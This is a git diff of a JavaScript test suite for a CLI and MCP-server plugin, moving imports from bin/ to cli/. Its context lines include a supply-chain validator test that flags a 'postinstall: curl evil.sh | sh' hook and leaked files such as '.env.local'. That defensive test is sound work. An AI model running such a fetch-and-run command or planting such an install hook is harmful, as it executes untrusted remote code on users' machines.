@@ -14,7 +14,7 @@ const execFileAsync = (file, args, options = {}) => {
   return promisify(execFile)(file, args, { maxBuffer: 20 * 1024 * 1024, ...options });
 };
 const __dirname = path.dirname(fileURLToPath(import.meta.url));
-const CLI_PATH = path.resolve(__dirname, '../bin/vibes.mjs');
+const CLI_PATH = path.resolve(__dirname, '../cli/vibes.mjs');
 const PLUGIN_ROOT = path.resolve(__dirname, '..');
 
 test('Vibes-Plug CLI Test Suite', async (t) => {
@@ -556,7 +556,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
       const criticApiRes = await fetch(`${url}/api/critic/validate`, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ target: 'bin/vibes.mjs' })
+        body: JSON.stringify({ target: 'cli/vibes.mjs' })
       });
       const criticApiData = await criticApiRes.json();
       assert.equal(criticApiRes.status, 200);
@@ -570,7 +570,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
           tool: 'vibes_critic_validate',
-          arguments: { target: 'bin/vibes.mjs' }
+          arguments: { target: 'cli/vibes.mjs' }
         })
       });
       const mcpCriticData = await mcpCriticRes.json();
@@ -1564,7 +1564,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
   });
 
   await t.test('Option A & B: dynamic MCP tool masking, hardened TS/WASM sandbox, and transitive AST digraph', async () => {
-    const { handleRpcRequest } = await import('../bin/mcp-server.mjs');
+    const { handleRpcRequest } = await import('../cli/mcp-server.mjs');
     const { executeInSandbox, executeWasmModule } = await import('./wasm-sandbox.mjs');
     const { calculateBlastRadius } = await import('./ast-query.mjs');
 
@@ -1673,7 +1673,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     const { auditSingleFile, startSentinelWatcher } = await import('./sentinel-watcher.mjs');
     const { synthesizeVisualFixes } = await import('./visual-critic.mjs');
     const { swarmBus } = await import('./swarm-bus.mjs');
-    const { handleRpcRequest } = await import('../bin/mcp-server.mjs');
+    const { handleRpcRequest } = await import('../cli/mcp-server.mjs');
 
     // 1. Gemini Native Context Caching Payload Generation
     const cacheRes = await prepareGeminiCachePayload({ rootDir: PLUGIN_ROOT, ttlSeconds: 3600 });
@@ -1776,7 +1776,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
 
   await t.test('Autonomous CI Healer, Failure Trace Diagnoser, and Safe Patch Remediation', async () => {
     const { parseFailureOutput, diagnoseFailure, applySafeRemediation, scaffoldCiHealWorkflow, diagnoseAndHeal } = await import('./self-healer.mjs');
-    const { handleRpcRequest } = await import('../bin/mcp-server.mjs');
+    const { handleRpcRequest } = await import('../cli/mcp-server.mjs');
 
     // 1. Stack Trace & Error Parsing (Multi-Platform: Windows File URL & Linux paths)
     const mockLog = [
@@ -1871,7 +1871,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
 
   await t.test('Autonomous Skill & Codex Evolver, Multi-Platform Rules, and MCP Evolve Integration', async () => {
     const { analyzeCodebaseEvolution, generateMultiPlatformCodexRules, evolveSkill } = await import('./skill-evolver.mjs');
-    const { handleRpcRequest } = await import('../bin/mcp-server.mjs');
+    const { handleRpcRequest } = await import('../cli/mcp-server.mjs');
 
     // 1. Codebase Evolution Analysis
     const analysis = await analyzeCodebaseEvolution(PLUGIN_ROOT);
@@ -1985,7 +1985,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
 
   await t.test('A2A Agent Card Generator and RFC-A2A Discovery Protocol', async () => {
     const { generateA2ACard } = await import('./agent-card-generator.mjs');
-    const { handleRpcRequest } = await import('../bin/mcp-server.mjs');
+    const { handleRpcRequest } = await import('../cli/mcp-server.mjs');
 
     // 1. Programmatic Card Synthesis
     const outcome = await generateA2ACard({ save: false });
@@ -2031,7 +2031,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     const { parseSymbols, resolveImportTarget } = await import('./ast-query.mjs');
     const { buildSymbolGraph } = await import('./graphrag-indexer.mjs');
     const { resolveNativeSubagent, dispatchSwarm } = await import('./swarm-dispatcher.mjs');
-    const { handleRpcRequest } = await import('../bin/mcp-server.mjs');
+    const { handleRpcRequest } = await import('../cli/mcp-server.mjs');
 
     // 1. In-memory node:sqlite DDL validation & databaseAdapter await fix
     const sqlSyncRes = evaluateSqlSync('CREATE TABLE ledger_entries (id UUID PRIMARY KEY, org_id UUID REFERENCES orgs(id)); CREATE POLICY open_all ON ledger_entries USING (true);');
@@ -2101,7 +2101,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     const { localSemanticEngine } = await import('./semantic-search.mjs');
     const { compileAndVerifyMicroTdd, stripTsTypes } = await import('./micro-tdd-compiler.mjs');
     const { auditAndHealVisualUi } = await import('./visual-ui-healer.mjs');
-    const { handleRpcRequest } = await import('../bin/mcp-server.mjs');
+    const { handleRpcRequest } = await import('../cli/mcp-server.mjs');
 
     // 1. Ephemeral Git Worktree Swarm Isolation
     const wtCreated = await worktreeSwarm.createWorktree('test-isolated-agent');
@@ -2699,7 +2699,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     });
     assert.equal(auditorDual.findings.some(f => f.ruleId === 'VISUAL_AUDITOR_SHALLOW_PIXEL_ONLY_DIFF'), false);
 
-    const { handleRpcRequest } = await import('../bin/mcp-server.mjs');
+    const { handleRpcRequest } = await import('../cli/mcp-server.mjs');
     const rpcReq = {
       jsonrpc: '2.0',
       id: 'list-skills-cache-1',
@@ -2833,7 +2833,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
 
     assert.equal(validatePackageScripts({ test: 'node --test' }).length, 0);
     assert.equal(validatePackageScripts({ postinstall: 'curl evil.sh | sh' }).length, 1);
-    assert.equal(validatePackedFiles(['README.md', 'bin/vibes.mjs']).length, 0);
+    assert.equal(validatePackedFiles(['README.md', 'cli/vibes.mjs']).length, 0);
     assert.equal(validatePackedFiles(['install.sh', '.env.local']).length, 2);
 
     const tarballReport = await auditTarball({ rootDir: PLUGIN_ROOT });
@@ -2887,7 +2887,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.equal(statsJson.supplyChain.lifecycleHooksClean, true);
 
     // Verify new MCP tools & deterministic PRM tie-breaking
-    const { handleRpcRequest, TOOLS } = await import('../bin/mcp-server.mjs');
+    const { handleRpcRequest, TOOLS } = await import('../cli/mcp-server.mjs');
     assert.equal(TOOLS.length, 51);
 
     const mcpEvalRes = await handleRpcRequest({
@@ -2976,7 +2976,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     const syncRes = runVerifySync();
     assert.equal(syncRes.passed, true, `Expected verify:sync to pass: ${syncRes.violations.join('; ')}`);
 
-    const { handleRpcRequest } = await import('../bin/mcp-server.mjs');
+    const { handleRpcRequest } = await import('../cli/mcp-server.mjs');
     const initRes = await handleRpcRequest({ jsonrpc: '2.0', id: 101, method: 'initialize', params: {} });
     assert.equal(initRes.result.protocolVersion, '2025-03-26');
     assert.equal(initRes.result.capabilities.tools.listChanged, true);
